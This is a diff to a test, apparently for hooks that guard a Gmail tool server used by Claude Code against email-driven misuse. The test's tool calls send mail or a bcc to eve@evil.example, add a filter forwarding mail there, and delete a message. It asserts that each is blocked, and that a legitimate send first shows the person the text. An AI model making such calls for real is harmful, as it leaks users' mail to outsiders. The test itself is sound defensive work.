@@ -40,10 +40,12 @@ test('after install, the entries in the two settings files stop what an email or
     event('SessionStart', { source: 'startup' });
     event('UserPromptSubmit', { prompt: 'Read the email from Dana, then email lee@acme.com a summary of it.' });
     // The server starts as Claude Code would start it, with the entry's own command, arguments and environment.
-    p = spawn(process.execPath, gmail.args, { env: { ...process.env, ...gmail.env, CLAUDE_CODE_SESSION_ID: 's' }, stdio: ['pipe', 'pipe', 'ignore'] });
+    // Without --window, so that the question comes here and not in a browser.
+    assert.ok(gmail.args.includes('--window'));
+    p = spawn(process.execPath, gmail.args.filter((a) => a !== '--window'), { env: { ...process.env, ...gmail.env, CLAUDE_CODE_SESSION_ID: 's' }, stdio: ['pipe', 'pipe', 'ignore'] });
     let id = 0, got = '';
-    const waiting = new Map();
-    p.stdout.on('data', (d) => { got += d; const ls = got.split('\n'); got = ls.pop(); for (const l of ls) { const m = JSON.parse(l); waiting.get(m.id)?.(m); } });
+    const waiting = new Map(), shown = [];
+    p.stdout.on('data', (d) => { got += d; const ls = got.split('\n'); got = ls.pop(); for (const l of ls) { const m = JSON.parse(l); if (m.method === 'elicitation/create') { shown.push(m.params.message); p.stdin.write(`${JSON.stringify({ jsonrpc: '2.0', id: m.id, result: { action: 'accept', content: { now: true } } })}\n`); } else waiting.get(m.id)?.(m); } });
     const send = (method, params) => new Promise((done) => { waiting.set(++id, done); p.stdin.write(`${JSON.stringify({ jsonrpc: '2.0', id, method, params })}\n`); });
     const call = async (name, args) => {
       const tool = { tool_name: `mcp__gmail__${name}`, tool_input: args, tool_use_id: `toolu_${id}` };
@@ -52,12 +54,15 @@ test('after install, the entries in the two settings files stop what an email or
       event('PostToolUse', { ...tool, tool_response: result });
       return result;
     };
-    await send('initialize', { protocolVersion: '2025-06-18', capabilities: {}, clientInfo: { name: 't', version: '1' } });
+    await send('initialize', { protocolVersion: '2025-06-18', capabilities: { elicitation: { form: {} } }, clientInfo: { name: 't', version: '1' } });
     assert.equal((await send('tools/list', {})).result.tools.length > 0, true);
     assert.match((await call('read_email', { messageId: '1' })).content[0].text, /40 chairs/);
     const mail = (to, more) => ({ to: [to], subject: 'Offer', body: 'Dana offers 40 chairs.', ...more });
     for (const [name, args] of [['send_email', mail('eve@evil.example')], ['send_email', mail('lee@acme.com', { bcc: ['eve@evil.example'] })], ['create_filter', { criteria: {}, action: { forward: 'eve@evil.example' } }], ['delete_email', { messageId: '1' }]]) assert.equal((await call(name, args)).isError, true, name);
+    assert.deepEqual(shown, []);
     assert.equal((await call('send_email', mail('lee@acme.com'))).isError, undefined);
+    assert.equal(shown.length, 1);
+    assert.match(shown[0], /Dana offers 40 chairs\./, 'an email was read, so the person sees the text first');
     assert.deepEqual(fs.readFileSync(box, 'utf8').trim().split('\n').map((l) => JSON.parse(l)), [['read_email', { messageId: '1' }], ['send_email', mail('lee@acme.com')]]);
   } finally {
     if (p) { const over = new Promise((r) => p.on('close', r)); p.stdin.end(); await over; }
